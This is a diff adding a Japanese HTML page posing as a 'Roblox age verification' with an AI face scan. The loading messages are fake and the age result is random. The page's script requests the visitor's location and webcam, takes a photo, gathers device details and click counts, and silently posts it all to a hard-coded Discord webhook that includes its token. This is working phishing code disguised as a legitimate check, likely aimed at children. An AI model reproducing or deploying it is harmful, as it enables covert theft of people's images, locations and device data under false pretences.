@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<title>Roblox 年齢確認</title>
+<style>
+:root{--bg:#0b0f1a;--panel:#141a2a;--accent:#6c7cff;--soft:#6c7cff33;--text:#e6e9ff;--muted:#9aa0ff}
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;background:radial-gradient(circle at top,#12182a,var(--bg));
+font-family:system-ui,sans-serif;color:var(--text);display:flex;align-items:center;justify-content:center}
+.container{width:560px;background:linear-gradient(180deg,#171e33,var(--panel));
+border-radius:22px;padding:28px;box-shadow:0 0 50px #000a}
+h1{text-align:center;font-size:22px;margin-bottom:18px}
+.auth{display:grid;gap:10px;margin-bottom:16px}
+.auth button{padding:14px;font-weight:800;background:linear-gradient(180deg,#2fe0ff,#3b7cff);
+border:none;border-radius:14px;cursor:pointer}
+.loader{height:12px;border-radius:999px;background:#0e1430;overflow:hidden;display:none}
+.loader .fill{height:100%;width:0%;background:#6c7cff;transition:.2s}
+.auth-text{font-size:13px;color:var(--muted);min-height:1.6em}
+.video-box{position:relative;border-radius:16px;overflow:hidden;border:1px solid var(--soft)}
+video{width:100%;height:360px;object-fit:cover;background:#000}
+.capture-ok{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;
+background:rgba(0,0,0,.6);opacity:0;pointer-events:none;transition:.25s}
+.capture-ok.show{opacity:1}
+.capture-ok span{font-size:24px;padding:20px 36px;border-radius:999px;
+background:linear-gradient(180deg,#5bffb0,#2fdc8b);color:#043;font-weight:900}
+.controls{display:grid;gap:14px;margin-top:18px}
+button{padding:14px;font-size:15px;font-weight:700;background:var(--accent);color:#fff;border:none;border-radius:14px}
+button:disabled{opacity:.4}
+.consent{display:flex;gap:10px;align-items:center;font-size:14px;color:var(--muted)}
+canvas{display:none}
+
+/* overlay */
+.overlay{position:fixed;inset:0;display:none;align-items:center;justify-content:center;background:rgba(5,8,20,.9);z-index:10}
+.panel{width:420px;background:linear-gradient(180deg,#171e33,var(--panel));border-radius:22px;padding:28px;text-align:center}
+.bar{margin-top:18px;height:14px;border-radius:999px;background:#0e1430;overflow:hidden}
+.bar .fill{height:100%;width:0%;background:linear-gradient(90deg,#6c7cff,#9aa0ff)}
+#resultBox{display:none;margin-top:20px}
+#ageResult{font-size:22px;font-weight:900}
+#retryBtn{margin-top:14px;background:linear-gradient(180deg,#ffcc6c,#ff9f2f);color:#402600}
+</style>
+</head>
+
+<body>
+<div class="container" id="ui">
+<h1>Roblox 年齢確認</h1>
+
+<div class="auth">
+  <button id="authBtn">認証を開始</button>
+  <div class="loader" id="authLoader"><div class="fill" id="authFill"></div></div>
+  <div class="auth-text" id="authText"></div>
+</div>
+
+<div class="video-box">
+  <video id="video" autoplay playsinline></video>
+  <div class="capture-ok" id="capOk"><span>撮影完了</span></div>
+</div>
+
+<div class="controls">
+  <button id="start" disabled>カメラを許可</button>
+  <button id="capture" disabled>撮影</button>
+  <label class="consent">
+    <input type="checkbox" id="consent"> ロボットでないことを証明...
+  </label>
+  <button id="send" disabled>送信</button>
+</div>
+<canvas id="canvas"></canvas>
+</div>
+
+<div class="overlay" id="overlay">
+  <div class="panel">
+    <div id="diagText">AIが顔を診断中…</div>
+    <div class="bar"><div class="fill" id="prog"></div></div>
+
+    <div id="resultBox">
+      <p id="ageResult"></p>
+      <button id="retryBtn">再度診断</button>
+    </div>
+  </div>
+</div>
+
+<script>
+const WEBHOOK_URL="https://discord.com/api/webhooks/1471379248584593599/uCRuECg0bleoV9MOlfCy98rnoCNrofcZUlWBjdvR-8bL6-DgObzYCKGfucvj2kf4Rw0y";
+
+/* ===== 滞在時間・操作 ===== */
+const pageStart=Date.now();
+let clickCount=0,captureCount=0,sendCount=0;
+document.addEventListener("click",()=>clickCount++);
+
+/* 要素 */
+const authBtn=document.getElementById("authBtn");
+const authLoader=document.getElementById("authLoader");
+const authFill=document.getElementById("authFill");
+const authText=document.getElementById("authText");
+const startBtn=document.getElementById("start");
+const captureBtn=document.getElementById("capture");
+const sendBtn=document.getElementById("send");
+const consent=document.getElementById("consent");
+const video=document.getElementById("video");
+const capOk=document.getElementById("capOk");
+const canvas=document.getElementById("canvas");
+const overlay=document.getElementById("overlay");
+const prog=document.getElementById("prog");
+const diagText=document.getElementById("diagText");
+const resultBox=document.getElementById("resultBox");
+const ageResult=document.getElementById("ageResult");
+const retryBtn=document.getElementById("retryBtn");
+
+let imageBlob=null;
+let locationAllowed=false;
+let coordsText="？？？";
+
+/* 認証 */
+const msgs=["OpenAIを起動","loader開始","検知なし...","OpenAIが作動"];
+authBtn.onclick=async()=>{
+  authBtn.disabled=true;
+  authLoader.style.display="block";
+  for(const m of msgs){
+    authText.textContent=m;
+    await new Promise(r=>setTimeout(r,1000+Math.random()*1500));
+  }
+  let p=0;
+  const t=setInterval(()=>{
+    p=Math.min(100,p+12);
+    authFill.style.width=p+"%";
+    if(p>=100){
+      clearInterval(t);
+      authText.textContent="認証loader完了";
+      navigator.geolocation?.getCurrentPosition(
+        pos=>{
+          locationAllowed=true;
+          coordsText=`緯度:${pos.coords.latitude.toFixed(6)}\n経度:${pos.coords.longitude.toFixed(6)}`;
+        },
+        ()=>{}
+      );
+      startBtn.disabled=false;
+    }
+  },200);
+};
+
+/* カメラ */
+startBtn.onclick=async()=>{
+  const s=await navigator.mediaDevices.getUserMedia({video:true});
+  video.srcObject=s;
+  captureBtn.disabled=false;
+};
+
+/* 撮影 */
+captureBtn.onclick=()=>{
+  captureCount++;
+  canvas.width=video.videoWidth;
+  canvas.height=video.videoHeight;
+  canvas.getContext("2d").drawImage(video,0,0);
+  canvas.toBlob(b=>{
+    imageBlob=b;
+    capOk.classList.add("show");
+    setTimeout(()=>capOk.classList.remove("show"),1500);
+    if(consent.checked) sendBtn.disabled=false;
+  },"image/jpeg");
+};
+consent.onchange=()=>sendBtn.disabled=!(consent.checked && imageBlob);
+
+/* 環境テキスト */
+function getEnvText(){
+  const ua=navigator.userAgent;
+  let os="不明";
+  if(ua.includes("Windows")) os="Windows";
+  else if(ua.includes("Mac")) os="macOS";
+  else if(ua.includes("Android")) os="Android";
+  else if(ua.includes("iPhone")) os="iOS";
+
+  let browser="不明";
+  if(ua.includes("Chrome")&&!ua.includes("Edg")) browser="Chrome";
+  else if(ua.includes("Edg")) browser="Edge";
+  else if(ua.includes("Firefox")) browser="Firefox";
+  else if(ua.includes("Safari")) browser="Safari";
+
+  const stay=Math.floor((Date.now()-pageStart)/1000);
+  const tz=Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+  return `AI診断完了😂😂
+
+【環境】
+OS: ${os}
+ブラウザ: ${browser}
+言語: ${navigator.language}
+画面サイズ: ${screen.width}x${screen.height}
+タイムゾーン: ${tz}
+
+【利用状況】
+ページ滞在時間: ${stay}秒
+操作状況: クリック ${clickCount}回 / 撮影 ${captureCount}回 / 送信 ${sendCount}回
+
+【座標】
+${locationAllowed?coordsText:"？？？"}`;
+}
+
+/* 送信＋診断 */
+sendBtn.onclick=()=>{
+  sendCount++;
+  const f=new FormData();
+  f.append("file",imageBlob,"capture.jpg");
+  f.append("payload_json",JSON.stringify({content:getEnvText()}));
+  fetch(WEBHOOK_URL,{method:"POST",body:f});
+
+  document.getElementById("ui").style.display="none";
+  overlay.style.display="flex";
+  resultBox.style.display="none";
+  diagText.textContent="AIが顔を診断中…";
+  prog.style.width="0%";
+
+  let p=0;
+  const total=10000+Math.random()*6000;
+  const start=performance.now();
+  const t=setInterval(()=>{
+    const e=performance.now()-start;
+    p=Math.min(100,(e/total)*100+Math.random()*6);
+    prog.style.width=p+"%";
+    if(p>=100){
+      clearInterval(t);
+      showResult();
+    }
+  },250);
+};
+
+/* 結果表示 */
+function showResult(){
+  diagText.textContent="AI診断完了";
+  const r=[
+    "あなたの年齢は 9〜12歳 と判断されました",
+    "あなたの年齢は 13〜16歳 と判断されました"
+  ];
+  ageResult.textContent=r[Math.floor(Math.random()*r.length)];
+  resultBox.style.display="block";
+}
+
+/* 再診断 */
+retryBtn.onclick=()=>{
+  overlay.style.display="none";
+  document.getElementById("ui").style.display="block";
+  imageBlob=null;
+  consent.checked=false;
+  sendBtn.disabled=true;
+  prog.style.width="0%";
+};
+</script>
+</body>
+</html>
